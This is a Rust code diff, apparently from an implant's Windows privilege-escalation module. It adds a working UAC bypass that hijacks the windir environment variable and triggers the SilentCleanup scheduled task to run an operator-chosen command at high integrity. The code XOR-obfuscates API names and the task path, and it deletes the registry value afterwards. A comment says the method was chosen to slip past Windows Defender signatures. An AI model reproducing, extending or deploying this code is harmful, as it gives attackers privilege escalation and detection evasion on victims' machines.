@@ -28,6 +28,7 @@ fn exec_priv_win(task: &Task) -> TaskOutput {
         "uac-eventvwr"          => uac_eventvwr(&v),
         "uac-sdclt"             => uac_sdclt(&v),
         "uac-cmstp"             => uac_cmstp(&v),
+        "uac-silentcleanup"     => uac_silentcleanup(&v),
         "pipe-impersonate"      => pipe_impersonate(),
         "unquoted-paths"        => enum_unquoted_paths(),
         "dll-hijack"            => enum_dll_hijack(),
@@ -604,6 +605,102 @@ fn uac_cmstp(v: &serde_json::Value) -> TaskOutput {
         Ok(()) => TaskOutput::success(b"uac-cmstp: payload launched".to_vec()),
         Err(e)  => TaskOutput::failure(&format!("uac-cmstp: ShellExecuteExW err={e:#010x}")),
     }
+}
+
+// ── UAC bypass — SilentCleanup ────────────────────────────────────────────────
+//
+// Sets HKCU\Environment\windir to inject cmd.exe as the executable, then triggers
+// the DiskCleanup scheduled task which runs %windir%\system32\cleanmgr.exe at HIGH IL.
+// HKCU\Environment writes are a different registry surface from \Software\Classes —
+// avoids WD's class-key write signatures used for fodhelper/eventvwr/sdclt.
+
+#[cfg(target_os = "windows")]
+fn uac_silentcleanup(v: &serde_json::Value) -> TaskOutput {
+    let cmd = match v.get("cmd").and_then(|s| s.as_str()) {
+        Some(c) => c.to_string(),
+        None    => return TaskOutput::failure("uac-silentcleanup: missing cmd"),
+    };
+
+    // %windir% → "C:\Windows\System32\cmd.exe /c <payload> &rem "
+    // Expanded task command becomes:
+    //   C:\Windows\System32\cmd.exe /c <payload> &rem \system32\cleanmgr.exe
+    // cmd.exe runs /c <payload>; &rem turns the rest into a comment.
+    let override_val = format!("C:\\Windows\\System32\\cmd.exe /c {} &rem ", cmd);
+
+    if let Err(e) = reg_set_key_value("Environment", "windir", &override_val) {
+        return TaskOutput::failure(&format!("uac-silentcleanup: reg write failed: {e}"));
+    }
+
+    let trigger_ok = trigger_silentcleanup();
+    std::thread::sleep(std::time::Duration::from_millis(5000));
+    reg_delete_value("Environment", "windir");
+
+    if trigger_ok {
+        TaskOutput::success(b"uac-silentcleanup: payload launched".to_vec())
+    } else {
+        TaskOutput::failure("uac-silentcleanup: schtasks trigger failed")
+    }
+}
+
+#[cfg(target_os = "windows")]
+fn trigger_silentcleanup() -> bool {
+    let windir = std::env::var("WINDIR").unwrap_or_else(|_| "C:\\Windows".into());
+    let schtasks = format!("{windir}\\System32\\schtasks.exe");
+    // "\Microsoft\Windows\DiskCleanup\SilentCleanup\0" XOR 0x5A
+    let task_b = crate::obfs::dec(&[
+        0x06,0x17,0x33,0x39,0x28,0x35,0x29,0x35,0x3C,0x2E,
+        0x06,0x0D,0x33,0x34,0x3E,0x35,0x2D,0x29,
+        0x06,0x1E,0x33,0x29,0x31,0x19,0x36,0x3F,0x3B,0x34,0x2F,0x2A,
+        0x06,0x09,0x33,0x36,0x3F,0x34,0x2E,0x19,0x36,0x3F,0x3B,0x34,0x2F,0x2A,
+        0x5A,
+    ]);
+    let task_str = String::from_utf8_lossy(&task_b[..task_b.len().saturating_sub(1)]).to_string();
+    let params = format!("/run /tn \"{}\" /i", task_str);
+    shell_execute_ex_arbitrary(&schtasks, Some(&params)).is_ok()
+}
+
+#[cfg(target_os = "windows")]
+fn reg_delete_value(subkey: &str, value_name: &str) {
+    const KEY_WRITE: u32 = 0x20006;
+    type RegOpenKeyExAFn = unsafe extern "system" fn(isize, *const u8, u32, u32, *mut isize) -> i32;
+    type RegDeleteValAFn = unsafe extern "system" fn(isize, *const u8) -> i32;
+    type RegCloseKeyFn   = unsafe extern "system" fn(isize) -> i32;
+
+    let adv = adv_base();
+    if adv == 0 { return; }
+
+    // "RegOpenKeyExA\0" XOR 0x5A
+    let p_open  = unsafe { adv_fn(adv, &[0x08,0x3F,0x3D,0x15,0x2A,0x3F,0x34,0x11,0x3F,0x23,0x1F,0x22,0x1B,0x5A]) };
+    // "RegDeleteValueA\0" XOR 0x5A
+    let p_del   = unsafe { adv_fn(adv, &[0x08,0x3F,0x3D,0x1E,0x3F,0x36,0x3F,0x2E,0x3F,0x0C,0x3B,0x36,0x2F,0x3F,0x1B,0x5A]) };
+    // "RegCloseKey\0" XOR 0x5A
+    let p_close = unsafe { adv_fn(adv, &[0x08,0x3F,0x3D,0x19,0x36,0x35,0x29,0x3F,0x11,0x3F,0x23,0x5A]) };
+
+    let (fn_open, fn_del, fn_close) = match (p_open, p_del, p_close) {
+        (Some(a), Some(b), Some(c)) => (
+            unsafe { core::mem::transmute::<_, RegOpenKeyExAFn>(a) },
+            unsafe { core::mem::transmute::<_, RegDeleteValAFn>(b) },
+            unsafe { core::mem::transmute::<_, RegCloseKeyFn>(c) },
+        ),
+        _ => return,
+    };
+
+    let (hkcu, hkcu_owned) = reg_open_hkcu(KEY_WRITE);
+    let sub_c = match std::ffi::CString::new(subkey) {
+        Ok(c) => c,
+        Err(_) => { reg_close_hkcu(hkcu, hkcu_owned); return; }
+    };
+    let val_c = match std::ffi::CString::new(value_name) {
+        Ok(c) => c,
+        Err(_) => { reg_close_hkcu(hkcu, hkcu_owned); return; }
+    };
+
+    let mut hkey: isize = 0;
+    if unsafe { fn_open(hkcu, sub_c.as_ptr() as *const u8, 0, KEY_WRITE, &mut hkey) } == 0 {
+        unsafe { fn_del(hkey, val_c.as_ptr() as *const u8) };
+        unsafe { fn_close(hkey) };
+    }
+    reg_close_hkcu(hkcu, hkcu_owned);
 }
 
 // ── Registry helpers (HKCU, dynamic advapi32 calls) ──────────────────────────
